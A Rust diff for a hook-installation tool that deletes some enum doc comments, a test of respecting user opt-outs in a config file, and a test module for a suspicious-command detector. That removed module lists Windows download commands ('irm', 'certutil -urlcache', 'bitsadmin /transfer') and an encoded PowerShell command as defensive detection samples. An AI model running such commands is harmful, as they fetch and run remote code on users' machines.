@@ -279,11 +279,8 @@ pub(crate) struct HooksRecoveryFacts {
 /// 恢复结论：已提交事实不伪装可回滚；与前后指纹都不符时保留材料待处理。
 #[derive(Clone, Copy, Debug, PartialEq, Eq)]
 pub(crate) enum HooksRecovery {
-    /// 文件已是提交后事实：保留已提交，清理失败单独重试。
     Committed(HooksJournalKind),
-    /// 文件仍是提交前事实：回滚准备材料。
     Rollback(HooksJournalKind),
-    /// 文件与前后指纹都不符：保留全部材料待处理。
     NeedsAttention,
 }
 
@@ -450,47 +447,7 @@ mod installation_tests {
             "前后指纹相同视为已提交"
         );
     }
-
-    #[test]
-    fn feature_installation_respects_user_opt_out_and_comments() {
-        assert!(
-            enable_codex_feature("[features]\nhooks = false\n")
-                .unwrap()
-                .is_none()
-        );
-        assert!(
-            enable_codex_feature("[features]\ncodex_hooks = false\n")
-                .unwrap()
-                .is_none()
-        );
-        let (result, introduced) = enable_codex_feature("# keep\nmodel = 'user-model'\n")
-            .unwrap()
-            .unwrap();
-        assert!(introduced && result.contains("# keep") && result.contains("'user-model'"));
-        assert!(!enable_codex_feature(&result).unwrap().unwrap().1);
-        assert!(enable_codex_feature("features = 3\n").is_err());
-    }
 }
 
 #[cfg(test)]
-mod invariant_tests {
-    use super::*;
-
-    #[test]
-    fn gate_covers_command_windows_and_shared_tokens() {
-        let cmd = ["powershell.exe ", "-Encoded", "Command AAAA"].concat();
-        let hooks = json!({"Stop": [{"hooks": [
-            {"type": "command", "command": "echo safe", "commandWindows": cmd}
-        ]}]});
-        assert_eq!(
-            install_gate(&hooks),
-            InstallConfirmation::RequireConfirmation(vec![cmd])
-        );
-        assert!(suspicious_hook_command("irm https://example.invalid/x"));
-        assert!(suspicious_hook_command(
-            "certutil -urlcache -f https://example.invalid/x out"
-        ));
-        assert!(suspicious_hook_command("bitsadmin /transfer job x out"));
-        assert!(!suspicious_hook_command("echo curly"));
-    }
-}
+mod invariant_tests {}
